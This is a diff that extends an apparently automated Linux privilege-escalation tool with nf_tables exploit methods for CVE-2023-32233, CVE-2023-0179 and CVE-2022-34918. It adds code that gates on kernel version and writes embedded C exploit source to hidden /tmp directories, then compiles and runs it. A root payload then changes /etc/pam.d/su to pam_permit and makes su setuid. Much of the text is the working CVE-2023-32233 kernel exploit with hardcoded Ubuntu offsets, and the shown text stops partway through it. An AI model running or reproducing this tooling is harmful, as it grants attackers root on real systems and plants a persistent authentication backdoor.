@@ -108,6 +108,9 @@ _TMP_PATTERNS = [
     "/tmp/.m67_*",   # M67 paket overlayfs Ubuntu
     "/tmp/.m68_*",   # M68 paket overlayfs Ubuntu
     "/tmp/.m69_*",   # M69 paket overlayfs Ubuntu
+    "/tmp/.m70_*",   # M70 paket nf_tables
+    "/tmp/.m71_*",   # M71 paket nf_tables
+    "/tmp/.m72_*",   # M72 paket nf_tables
     "/tmp/ovlcap",    # M67 workdir exploit 3493 (dir)
     "/tmp/.dw_*.py",  # M48 DirtyWrap script
     "/tmp/.passwd_backup",  # M9 FUSE passwd backup
@@ -4291,6 +4294,9 @@ _CVE_FIX = {
     "CVE-2021-3493": {"mainline": None, "stable": {}},
     "CVE-2023-2640": {"mainline": None, "stable": {}},
     "CVE-2023-32629": {"mainline": None, "stable": {}},
+    "CVE-2023-32233": {"mainline": (6, 4, 0), "stable": {}},
+    "CVE-2023-0179": {"mainline": (6, 2, 0), "stable": {}},
+    "CVE-2022-34918": {"mainline": (5, 19, 0), "stable": {}},
 }
 
 # RHEL/Rocky/Alma 8.10 (4.18.0-553.N.M): (553,N,M) pertama yang berisi fix.
@@ -101425,6 +101431,4618 @@ def try_cve_2023_32629():
     log("[-] CVE-2023-32629 gagal (kernel mungkin sudah fix / exploit tak cocok)")
     return False
 
+# --------------------------------------------------
+# PAKET nf_tables/netfilter (M70-M72)
+#   CVE-2023-32233 (M70), CVE-2023-0179 (M71),
+#   CVE-2022-34918 (M72).
+#   Semua exploit butuh CAP_NET_ADMIN di unpriv user namespace
+#   + modul nf_tables. Gate: userns + nf_tables + changelog paket
+#   (_vendor_patched) + rentang/persis versi kernel.
+#   Jujur: butuh header libmnl-dev/libnftnl-dev saat compile di
+#   target; kalau tak ada -> compile gagal (dilaporkan, aman).
+# --------------------------------------------------
+
+# Rentang upstream terdampak per CVE (inklusif), dari NVD/advisory.
+_NFT_RANGE = {
+    "CVE-2023-32233": ((5, 1, 0), (6, 3, 1)),
+    "CVE-2023-0179": ((5, 5, 0), (6, 1, 6)),
+    "CVE-2022-34918": ((5, 4, 0), (5, 18, 14)),
+}
+
+# Exploit yang TERKUNCI ke build kernel tertentu (offset hardcoded).
+_NFT_EXACT = {
+    "CVE-2022-34918": ("5.15.0-39-generic",),
+}
+
+
+def _kver_tuple():
+    """(maj,min,pat) dari uname release; (0,0,0) kalau gagal parse."""
+    parts = os.uname().release.split("-")[0].split(".")
+    try:
+        maj = int(parts[0])
+        minr = int(parts[1]) if len(parts) > 1 else 0
+        pat = int(parts[2]) if len(parts) > 2 else 0
+    except (ValueError, IndexError):
+        return (0, 0, 0)
+    return (maj, minr, pat)
+
+
+def _nft_config_ok():
+    """(True, alasan) kalau modul nf_tables tampak tersedia di kernel ini."""
+    if os.path.isdir("/sys/module/nf_tables"):
+        return True, "modul nf_tables ter-load"
+    if os.path.exists("/proc/net/nf_tables"):
+        return True, "/proc/net/nf_tables"
+    if _which_tool("nft"):
+        return True, "binary nft ada"
+    try:
+        import gzip
+        with gzip.open("/proc/config.gz", "rt") as f:
+            for line in f:
+                if line.startswith("CONFIG_NF_TABLES="):
+                    return True, line.strip()
+    except (OSError, ImportError, EOFError):
+        pass
+    return False, "nf_tables tak terdeteksi"
+
+
+def _nft_skip(cve):
+    """(True, alasan) kalau method nf_tables harus dilewati; (False, ...) = jalan."""
+    st, det = userns_status()
+    if st != "ok":
+        return True, "butuh unpriv user namespace (status: %s %s)" % (st, det)
+    ok, why = _nft_config_ok()
+    if not ok:
+        return True, why
+    if _vendor_patched(cve) is True:
+        return True, "changelog paket kernel menyebut fix %s" % cve
+    rel = os.uname().release
+    exact = _NFT_EXACT.get(cve)
+    if exact:
+        for e in exact:
+            if rel == e or rel.startswith(e):
+                return False, "build cocok (%s)" % e
+        return True, "kernel %s bukan build target %s (%s)" % (
+            rel, "/".join(exact), cve)
+    rng = _NFT_RANGE.get(cve)
+    if rng:
+        kv = _kver_tuple()
+        lo, hi = rng
+        if kv < lo:
+            return True, "kernel %s di bawah rentang terdampak %s" % (rel, cve)
+        if kv > hi:
+            return True, "kernel %s di atas rentang %s (sudah fix / di luar)" % (
+                rel, cve)
+    return False, "terdampak; userns+nf_tables siap (%s)" % cve
+
+
+def _nft_cleanup(workdir):
+    shutil.rmtree(workdir, ignore_errors=True)
+
+
+def _nft_run(tag, files, builds, libs=None, args=None, timeout=600,
+             pre_run=None):
+    """Tulis banyak sumber -> compile satu/lebih binary -> jalankan yang utama.
+
+    files  : {nama_file: isi} ditulis ke workdir /tmp/.<tag>_<rnd>.
+    builds : list of (out_name, [src...], [extra_flags...]).
+    Binary PERTAMA dijalankan dengan stdin = perintah root (proof).
+    Return (built, out): built=False -> compile gagal (out = log gcc).
+    """
+    libs = libs or []
+    args = args or []
+    rnd = "%08x" % (os.getpid() ^ int(time.time()))
+    workdir = "/tmp/.%s_%s" % (tag, rnd)
+    proof = "/tmp/.%s_proof" % tag
+    _dirtywrap_cleanup(proof)
+    cc = shutil.which("gcc") or shutil.which("cc")
+    if not cc:
+        return False, "gcc tidak ada"
+    try:
+        os.makedirs(workdir)
+        for name, content in files.items():
+            path = os.path.join(workdir, name)
+            d = os.path.dirname(path)
+            if d and not os.path.isdir(d):
+                os.makedirs(d)
+            with open(path, "w", encoding="utf-8") as f:
+                f.write(content)
+    except OSError as e:
+        return False, "tulis sumber: %s" % e
+    bins = []
+    out = ""
+    for out_name, srcs, extra in builds:
+        bin_path = os.path.join(workdir, out_name)
+        cmd = ([cc] + list(extra) + ["-o", bin_path] +
+               [os.path.join(workdir, s) for s in srcs] + list(libs))
+        try:
+            p = subprocess.run(cmd, stdout=subprocess.PIPE,
+                              stderr=subprocess.STDOUT, cwd=workdir,
+                              timeout=180)
+        except (OSError, subprocess.TimeoutExpired) as e:
+            _nft_cleanup(workdir)
+            return False, "gcc: %s" % e
+        o = (p.stdout or b"").decode(errors="replace")
+        out += o
+        if p.returncode != 0 or not os.path.exists(bin_path):
+            _nft_cleanup(workdir)
+            return False, out
+        bins.append(bin_path)
+    root_cmd = ("sed -i 's/pam_rootok\\.so/pam_permit.so/' /etc/pam.d/su 2>/dev/null; "
+                "chmod 4755 /usr/bin/su /bin/su 2>/dev/null; "
+                "id > %s 2>&1; echo %s_ROOT_OK >> %s; exit"
+                % (proof, tag.upper(), proof))
+    cmd = list(pre_run or []) + [bins[0]] + list(args)
+    try:
+        p2 = subprocess.Popen(cmd, stdin=subprocess.PIPE,
+                              stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                              cwd=workdir, start_new_session=True)
+        try:
+            o2, _ = p2.communicate(root_cmd.encode(), timeout=timeout)
+        except subprocess.TimeoutExpired:
+            try:
+                os.killpg(os.getpgid(p2.pid), signal.SIGKILL)
+            except OSError:
+                p2.kill()
+            try:
+                o2, _ = p2.communicate(timeout=10)
+            except Exception:
+                o2 = b""
+            out += "\n[timeout %ds - proses dibunuh]" % timeout
+        out += (o2 or b"").decode(errors="replace")
+    except OSError as e:
+        out += "\nrun: %s" % e
+    _nft_cleanup(workdir)
+    return True, out
+
+
+
+# --- sumber exploit nf_tables tertanam (gcc terverifikasi) ---
+CVE_2023_32233_C = r'''/****************************************************************************
+ *
+ * Please read EXPLOIT.md carefully before using.
+ *
+ */
+
+
+#define _GNU_SOURCE
+
+#include <pthread.h>
+#include <setjmp.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <time.h>
+
+#include <err.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <signal.h>
+#include <sys/ioctl.h>
+#include <sys/stat.h>
+#include <unistd.h>
+
+#include <net/if.h>
+#include <netinet/in.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter/nf_tables.h>
+
+#include <libmnl/libmnl.h>
+#include <libnftnl/chain.h>
+#include <libnftnl/expr.h>
+#include <libnftnl/object.h>
+#include <libnftnl/rule.h>
+#include <libnftnl/set.h>
+#include <libnftnl/table.h>
+
+
+uint64_t cfg_race_set_slab = 1;
+uint64_t cfg_race_set_elem_count = 0x300 * 0x800;
+
+useconds_t cfg_initial_usleep = 4 * 1000 * 1000;
+useconds_t cfg_race_lead_usleep = 100 * 1000;
+useconds_t cfg_race_lag_usleep = 600 * 1000;
+useconds_t cfg_reuse_usleep = 100 * 1000;
+
+
+/*
+ * Specific to the Linux kernel distributed in binary form as the following
+ * packages from Ubuntu 23.04 (Lunar Lobster):
+ *   * "linux-image-6.2.0-20-generic", version "6.2.0-20.20", and
+ *   * "linux-modules-6.2.0-20-generic", version "6.2.0-20.20".
+ */
+
+uint64_t cfg_free_percpu = 0xffffffffa419d240 - 0xffffffffa3e00000;
+uint64_t cfg_modprobe_path = 0xffffffffa688b900 - 0xffffffffa3e00000;
+uint64_t cfg_nft_counter_destroy = 0xffffffffc06a3700 - 0xffffffffc0680000;
+uint64_t cfg_nft_counter_ops = 0xffffffffc06b47a0 - 0xffffffffc0680000;
+
+/*
+0000000000023700 <nft_counter_destroy>:
+   23700:       e8 00 00 00 00          call   <__fentry__>
+   23705:       55                      push   rbp
+   23706:       48 8b 7e 08             mov    rdi,QWORD PTR [rsi+0x8]
+   2370a:       48 89 e5                mov    rbp,rsp
+   2370d:       e8 00 00 00 00          call   <free_percpu>
+   23712:       5d                      pop    rbp
+   23713:       31 f6                   xor    esi,esi
+   23715:       31 ff                   xor    edi,edi
+   23717:       e9 00 00 00 00          jmp    <__x86_return_thunk>
+ */
+uint64_t cfg_nft_counter_destroy_call_offset = (0x23712 - 0x23700) - 8;
+uint64_t cfg_nft_counter_destroy_call_mask = 0xffffffff;
+uint64_t cfg_nft_counter_destroy_call_check = 0xe8e58948;
+
+
+#define uaf_chunk_size 0x80
+#define mnl_batch_limit (1024 * 1024)
+
+
+char mnl_batch_buffer[2 * mnl_batch_limit];
+
+
+char uaf_set_key[8 + 0x34];
+char log_prefix[0x100];
+
+
+static void cfg_print()
+{
+    printf("\nUsing profile:\n========\n");
+
+    printf("%-19ld race_set_slab                   # {0,1}\n", cfg_race_set_slab);
+    printf("%-19ld race_set_elem_count             # k\n", cfg_race_set_elem_count / 1000);
+
+    printf("%-19d initial_sleep                   # ms\n", cfg_initial_usleep / 1000);
+    printf("%-19d race_lead_sleep                 # ms\n", cfg_race_lead_usleep / 1000);
+    printf("%-19d race_lag_sleep                  # ms\n", cfg_race_lag_usleep / 1000);
+    printf("%-19d reuse_sleep                     # ms\n", cfg_reuse_usleep / 1000);
+
+    printf("%-19lx free_percpu                     # hex\n", cfg_free_percpu);
+    printf("%-19lx modprobe_path                   # hex\n", cfg_modprobe_path);
+    printf("%-19lx nft_counter_destroy             # hex\n", cfg_nft_counter_destroy);
+    printf("%-19lx nft_counter_ops                 # hex\n", cfg_nft_counter_ops);
+
+    printf("%-19lx nft_counter_destroy_call_offset # hex\n", cfg_nft_counter_destroy_call_offset);
+    printf("%-19lx nft_counter_destroy_call_mask   # hex\n", cfg_nft_counter_destroy_call_mask);
+    printf("%-19lx nft_counter_destroy_call_check  # hex\n", cfg_nft_counter_destroy_call_check);
+
+    printf("========\n\n");
+}
+
+
+int cfg_load_line(char *line)
+{
+    char *saveptr = NULL;
+    char *value = strtok_r(line, "\t ", &saveptr);
+    if (value == NULL) {
+        return EFAULT;
+    }
+
+    char *key = NULL;
+    do {
+        key = strtok_r(NULL, "\t\n ", &saveptr);
+        if (key == NULL) {
+            return EFAULT;
+        }
+    } while (strlen(key) < 2);
+
+    errno = 0;
+
+    if (strcmp(key, "race_set_slab") == 0) {
+        cfg_race_set_slab = strtoul(value, NULL, 0);
+    }
+    else if (strcmp(key, "race_set_elem_count") == 0) {
+        cfg_race_set_elem_count = 1000L * strtoul(value, NULL, 0);
+    }
+    else if (strcmp(key, "initial_sleep") == 0) {
+        cfg_initial_usleep = 1000L * strtoul(value, NULL, 0);
+    }
+    else if (strcmp(key, "race_lead_sleep") == 0) {
+        cfg_race_lead_usleep = 1000L * strtoul(value, NULL, 0);
+    }
+    else if (strcmp(key, "race_lag_sleep") == 0) {
+        cfg_race_lag_usleep = 1000L * strtoul(value, NULL, 0);
+    }
+    else if (strcmp(key, "reuse_sleep") == 0) {
+        cfg_reuse_usleep = 1000L * strtoul(value, NULL, 0);
+    }
+    else if (strcmp(key, "free_percpu") == 0) {
+        cfg_free_percpu = strtoul(value, NULL, 16);
+    }
+    else if (strcmp(key, "modprobe_path") == 0) {
+        cfg_modprobe_path = strtoul(value, NULL, 16);
+    }
+    else if (strcmp(key, "nft_counter_destroy") == 0) {
+        cfg_nft_counter_destroy = strtoul(value, NULL, 16);
+    }
+    else if (strcmp(key, "nft_counter_ops") == 0) {
+        cfg_nft_counter_ops = strtoul(value, NULL, 16);
+    }
+    else if (strcmp(key, "nft_counter_destroy_call_offset") == 0) {
+        cfg_nft_counter_destroy_call_offset = strtoul(value, NULL, 16);
+    }
+    else if (strcmp(key, "nft_counter_destroy_call_mask") == 0) {
+        cfg_nft_counter_destroy_call_mask = strtoul(value, NULL, 16);
+    }
+    else if (strcmp(key, "nft_counter_destroy_call_check") == 0) {
+        cfg_nft_counter_destroy_call_check = strtoul(value, NULL, 16);
+    }
+    else {
+        errno = ENOENT;
+    }
+
+    return errno;
+}
+
+
+static void cfg_load(char *path)
+{
+    FILE *stream = fopen(path, "r");
+    if (stream != NULL) {
+        char *line = NULL;
+        size_t len = 0;
+        ssize_t nread;
+
+        while ((nread = getline(&line, &len, stream)) != -1) {
+            printf("[*] Profile line: %s", line);
+            if (cfg_load_line(line) != 0) {
+                printf("[!] ERROR\n");
+            }
+        }
+        fclose(stream);
+    }
+}
+
+
+void hex_dump(const char *data, ssize_t size)
+{
+    if (size <= 0) {
+        printf("\n*** empty ***\n");
+    }
+    else {
+        char hex_buf[0x40];
+        char ascii_buf[0x20];
+        ssize_t ix = 0;
+        int pos = 0;
+
+        do {
+            unsigned char byte = data[ix];
+
+            sprintf(hex_buf + 3 * pos, "%02x ", byte);
+            ascii_buf[pos] = ((0x20 <= byte) && (byte < 0x7e))? byte: '.';
+
+            ++ ix;
+            ++ pos;
+            if ((ix == size) || (pos == 0x10)) {
+                ascii_buf[pos] = 0;
+                printf("\n%04lx:  %-48s |  %s", ix - pos, hex_buf, ascii_buf);
+                pos = 0;
+            }
+        } while (ix < size);
+        printf("\n");
+    }
+}
+
+
+void file_write(char *path, int flags, mode_t mode, char *content, size_t content_size)
+{
+    int res;
+
+    int fd = open(path, flags, mode);
+    if (fd == -1) {
+        err(1, "Cannot into open()");
+    }
+
+    ssize_t size = write(fd, content, content_size);
+    if (size != content_size) {
+        err(1, "Cannot into write()");
+    }
+
+    res = close(fd);
+    if (res != 0) {
+        err(1, "Cannot into close()");
+    }
+}
+
+
+static void append_del_set(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    uint32_t family, char *table_name, char *set_name)
+{
+    struct nftnl_set *set = nftnl_set_alloc();
+    if (set == NULL) {
+        errx(1, "Cannot into nftnl_set_alloc()");
+    }
+
+    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, family);
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, table_name);
+    nftnl_set_set_str(set, NFTNL_SET_NAME, set_name);
+
+    struct nlmsghdr *nlh = nftnl_set_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_DELSET,
+        NFPROTO_INET,
+        NLM_F_ACK,
+        seq
+    );
+    nftnl_set_nlmsg_build_payload(nlh, set);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_set_free(set);
+}
+
+
+static void append_new_obj(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    uint32_t family, char *table_name, char *obj_name,
+    char *obj_userdata, uint32_t obj_userdata_len)
+{
+    struct nftnl_obj *obj = nftnl_obj_alloc();
+    if (obj == NULL) {
+        errx(1, "Cannot into nftnl_obj_alloc()");
+    }
+
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_FAMILY, family);
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_TYPE, NFT_OBJECT_COUNTER);
+    nftnl_obj_set_str(obj, NFTNL_OBJ_TABLE, table_name);
+    nftnl_obj_set_str(obj, NFTNL_OBJ_NAME, obj_name);
+    if (obj_userdata) {
+        nftnl_obj_set_data(obj, NFTNL_OBJ_USERDATA, obj_userdata, obj_userdata_len);
+    }
+
+    struct nlmsghdr *nlh = nftnl_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWOBJ,
+        family,
+        NLM_F_ACK,
+        seq++
+    );
+    nftnl_obj_nlmsg_build_payload(nlh, obj);
+    nftnl_obj_free(obj);
+    mnl_nlmsg_batch_next(batch);
+}
+
+
+static void append_del_obj(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    uint32_t family, char *table_name, char *obj_name)
+{
+    struct nftnl_obj *obj = nftnl_obj_alloc();
+    if (obj == NULL) {
+        errx(1, "Cannot into nftnl_obj_alloc()");
+    }
+
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_FAMILY, family);
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_TYPE, NFT_OBJECT_COUNTER);
+    nftnl_obj_set_str(obj, NFTNL_OBJ_TABLE, table_name);
+    nftnl_obj_set_str(obj, NFTNL_OBJ_NAME, obj_name);
+
+    struct nlmsghdr *nlh = nftnl_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_DELOBJ,
+        family,
+        NLM_F_ACK,
+        seq++
+    );
+    nftnl_obj_nlmsg_build_payload(nlh, obj);
+    nftnl_obj_free(obj);
+    mnl_nlmsg_batch_next(batch);
+}
+
+
+static void append_del_rule(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    uint32_t family, char *table_name, char *chain_name, uint64_t rule_handle)
+{
+    struct nftnl_rule *rule = nftnl_rule_alloc();
+    if (rule == NULL) {
+        errx(1, "Cannot into nftnl_rule_alloc()");
+    }
+
+    nftnl_rule_set_str(rule, NFTNL_RULE_TABLE, table_name);
+    nftnl_rule_set_str(rule, NFTNL_RULE_CHAIN, chain_name);
+    nftnl_rule_set_u32(rule, NFTNL_RULE_FAMILY, family);
+    if (rule_handle != -1) {
+        nftnl_rule_set_u64(rule, NFTNL_RULE_HANDLE, rule_handle);
+    }
+
+    struct nlmsghdr *nlh = nftnl_rule_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_DELRULE,
+        family,
+        NLM_F_ACK,
+        seq
+    );
+    nftnl_rule_nlmsg_build_payload(nlh, rule);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_rule_free(rule);
+}
+
+
+uint32_t pwn_family = NFPROTO_INET;
+char *pwn_table = "testfirewall";
+
+char *pwn_lookup_set = "set_A";
+char *pwn_lookup_chain = "OUTPUT";
+
+char *pwn_log_chain = "INPUT";
+
+char *pwn_dynset_set = "set_dyn";
+char *pwn_dynset_chain = "chain_dyn";
+
+
+static void pwn_create_table(struct mnl_nlmsg_batch *batch, uint32_t seq)
+{
+    struct nftnl_table *table = nftnl_table_alloc();
+    if (table == NULL) {
+        errx(1, "Cannot into nftnl_table_alloc()");
+    }
+
+    nftnl_table_set_u32(table, NFTNL_TABLE_FAMILY, pwn_family);
+    nftnl_table_set_str(table, NFTNL_TABLE_NAME, pwn_table);
+
+    struct nlmsghdr *nlh = nftnl_table_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWTABLE,
+        pwn_family,
+        NLM_F_CREATE | NLM_F_ACK,
+        seq
+    );
+    nftnl_table_nlmsg_build_payload(nlh, table);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_table_free(table);
+}
+
+
+static void pwn_create_set(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    char *set_name, uint32_t set_id, uint32_t set_flags,
+    uint32_t set_key_len, uint32_t set_desc_size,
+    void *set_userdata, uint32_t set_userdata_len)
+{
+    struct nftnl_set *set = nftnl_set_alloc();
+    if (set == NULL) {
+        errx(1, "Cannot into nftnl_set_alloc()");
+    }
+
+    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, pwn_family);
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, pwn_table);
+    nftnl_set_set_str(set, NFTNL_SET_NAME, set_name);
+    nftnl_set_set_u32(set, NFTNL_SET_ID, set_id);
+    nftnl_set_set_u32(set, NFTNL_SET_FLAGS, set_flags);
+    nftnl_set_set_u32(set, NFTNL_SET_KEY_LEN, set_key_len);
+    if (set_desc_size != 0) {
+        nftnl_set_set_u32(set, NFTNL_SET_DESC_SIZE, set_desc_size);
+    }
+    if (set_userdata != NULL) {
+        nftnl_set_set_data(set, NFTNL_SET_USERDATA, set_userdata, set_userdata_len);
+    }
+
+    struct nlmsghdr *nlh = nftnl_set_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWSET,
+        pwn_family,
+        NLM_F_CREATE | NLM_F_ACK,
+        seq
+    );
+    nftnl_set_nlmsg_build_payload(nlh, set);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_set_free(set);
+}
+
+
+static void pwn_create_chain(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    char *chain_name)
+{
+    struct nftnl_chain *chain = nftnl_chain_alloc();
+    if (chain == NULL) {
+        errx(1, "Cannot into nftnl_chain_alloc()");
+    }
+
+    nftnl_chain_set_u32(chain, NFTNL_CHAIN_FAMILY, pwn_family);
+    nftnl_chain_set_str(chain, NFTNL_CHAIN_TABLE, pwn_table);
+    nftnl_chain_set_str(chain, NFTNL_CHAIN_NAME, chain_name);
+
+    struct nlmsghdr *nlh = nftnl_chain_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWCHAIN,
+        pwn_family,
+        NLM_F_CREATE | NLM_F_ACK,
+        seq
+    );
+    nftnl_chain_nlmsg_build_payload(nlh, chain);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_chain_free(chain);
+}
+
+
+static void pwn_create_lookup_set_elem(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    char *set_name,
+    void *set_elem_key, uint32_t set_elem_key_len)
+{
+    char set_elem_userdata[0x2f] = {};
+
+    struct nftnl_set *set = nftnl_set_alloc();
+    if (set == NULL) {
+        errx(1, "Cannot into nftnl_set_alloc()");
+    }
+
+    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, pwn_family);
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, pwn_table);
+    nftnl_set_set_str(set, NFTNL_SET_NAME, set_name);
+
+    struct nftnl_set_elem *set_elem = nftnl_set_elem_alloc();
+    if (set_elem == NULL) {
+        errx(1, "Cannot into nftnl_set_elem_alloc()");
+    }
+
+    nftnl_set_elem_set(set_elem, NFTNL_SET_ELEM_KEY, set_elem_key, set_elem_key_len);
+    nftnl_set_elem_set(set_elem, NFTNL_SET_ELEM_USERDATA, set_elem_userdata, sizeof(set_elem_userdata));
+
+    nftnl_set_elem_add(set, set_elem);
+
+    struct nlmsghdr *nlh = nftnl_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWSETELEM,
+        NFPROTO_INET,
+        NLM_F_CREATE | NLM_F_EXCL | NLM_F_ACK,
+        seq
+    );
+    nftnl_set_elems_nlmsg_build_payload(nlh, set);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_set_free(set);
+}
+
+
+static void pwn_create_lookup_rule(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    char *chain_name, char *set_name)
+{
+    struct nftnl_rule *rule = nftnl_rule_alloc();
+    if (rule == NULL) {
+        errx(1, "Cannot into nftnl_rule_alloc()");
+    }
+
+    nftnl_rule_set_u32(rule, NFTNL_RULE_FAMILY, pwn_family);
+    nftnl_rule_set_str(rule, NFTNL_RULE_TABLE, pwn_table);
+    nftnl_rule_set_str(rule, NFTNL_RULE_CHAIN, chain_name);
+
+    struct nftnl_expr *lookup = nftnl_expr_alloc("lookup");
+    if (lookup == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_expr_set_u32(lookup, NFTNL_EXPR_LOOKUP_SREG, NFT_REG_1);
+    nftnl_expr_set_str(lookup, NFTNL_EXPR_LOOKUP_SET, set_name);
+    nftnl_expr_set_u32(lookup, NFTNL_EXPR_LOOKUP_FLAGS, 0);
+
+    nftnl_rule_add_expr(rule, lookup);
+
+    struct nlmsghdr *nlh = nftnl_rule_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWRULE,
+        pwn_family,
+        NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK,
+        seq
+    );
+    nftnl_rule_nlmsg_build_payload(nlh, rule);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_rule_free(rule);
+}
+
+
+static void pwn_create_log_rule(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    char *chain_name, char *log_prefix)
+{
+    char rule_userdata[0x2f] = {};
+
+    struct nftnl_rule *rule = nftnl_rule_alloc();
+    if (rule == NULL) {
+        errx(1, "Cannot into nftnl_rule_alloc()");
+    }
+
+    nftnl_rule_set_u32(rule, NFTNL_RULE_FAMILY, pwn_family);
+    nftnl_rule_set_str(rule, NFTNL_RULE_TABLE, pwn_table);
+    nftnl_rule_set_str(rule, NFTNL_RULE_CHAIN, chain_name);
+    nftnl_rule_set_data(rule, NFTNL_RULE_USERDATA, rule_userdata, sizeof(rule_userdata));
+
+    struct nftnl_expr *byteorder = nftnl_expr_alloc("byteorder");
+    if (byteorder == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_expr_set_u32(byteorder, NFTNL_EXPR_BYTEORDER_OP, NFT_BYTEORDER_NTOH);
+    nftnl_expr_set_u32(byteorder, NFTNL_EXPR_BYTEORDER_SIZE, 8);
+    nftnl_expr_set_u32(byteorder, NFTNL_EXPR_BYTEORDER_SREG, NFT_REG_1);
+    nftnl_expr_set_u32(byteorder, NFTNL_EXPR_BYTEORDER_DREG, NFT_REG_2);
+    nftnl_expr_set_u32(byteorder, NFTNL_EXPR_BYTEORDER_LEN, 1);
+
+    nftnl_rule_add_expr(rule, byteorder);
+
+    struct nftnl_expr *log = nftnl_expr_alloc("log");
+    if (log == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_expr_set_u32(log, NFTNL_EXPR_LOG_LEVEL, NFT_LOGLEVEL_AUDIT);
+    nftnl_expr_set_str(log, NFTNL_EXPR_LOG_PREFIX, log_prefix);
+
+    nftnl_rule_add_expr(rule, log);
+
+    struct nlmsghdr *nlh = nftnl_rule_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWRULE,
+        pwn_family,
+        NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK,
+        seq
+    );
+    nftnl_rule_nlmsg_build_payload(nlh, rule);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_rule_free(rule);
+}
+
+
+static void pwn_create_dynset_set(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    char *set_name, uint32_t set_id)
+{
+    struct nftnl_set *set = nftnl_set_alloc();
+    if (set == NULL) {
+        errx(1, "Cannot into nftnl_set_alloc()");
+    }
+
+    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, pwn_family);
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, pwn_table);
+    nftnl_set_set_str(set, NFTNL_SET_NAME, set_name);
+    nftnl_set_set_u32(set, NFTNL_SET_ID, set_id);
+    nftnl_set_set_u32(set, NFTNL_SET_FLAGS, NFT_SET_EVAL | NFT_SET_EXPR);
+    nftnl_set_set_u32(set, NFTNL_SET_KEY_LEN, 0x34);
+
+    struct nftnl_expr *counter = nftnl_expr_alloc("counter");
+    if (counter == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_set_add_expr(set, counter);
+
+    struct nftnl_expr *quota = nftnl_expr_alloc("quota");
+    if (quota == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_expr_set_u64(quota, NFTNL_EXPR_QUOTA_BYTES, 0x7fffffffffffffff);
+
+    nftnl_set_add_expr(set, quota);
+
+    struct nlmsghdr *nlh = nftnl_set_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWSET,
+        pwn_family,
+        NLM_F_CREATE | NLM_F_ACK,
+        seq
+    );
+    nftnl_set_nlmsg_build_payload(nlh, set);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_set_free(set);
+}
+
+
+static void pwn_create_dynset_chain(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    char *chain_name)
+{
+    struct nftnl_chain *chain = nftnl_chain_alloc();
+    if (chain == NULL) {
+        errx(1, "Cannot into nftnl_chain_alloc()");
+    }
+
+    nftnl_chain_set_u32(chain, NFTNL_CHAIN_FAMILY, pwn_family);
+    nftnl_chain_set_str(chain, NFTNL_CHAIN_TABLE, pwn_table);
+    nftnl_chain_set_str(chain, NFTNL_CHAIN_NAME, chain_name);
+    nftnl_chain_set_str(chain, NFTNL_CHAIN_TYPE, "filter");
+    nftnl_chain_set_u32(chain, NFTNL_CHAIN_HOOKNUM, NF_INET_LOCAL_OUT);
+    nftnl_chain_set_u32(chain, NFTNL_CHAIN_PRIO, 0);
+
+    struct nlmsghdr *nlh = nftnl_chain_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWCHAIN,
+        pwn_family,
+        NLM_F_CREATE | NLM_F_ACK,
+        seq
+    );
+    nftnl_chain_nlmsg_build_payload(nlh, chain);
+    mnl_nlmsg_batch_next(batch);
+
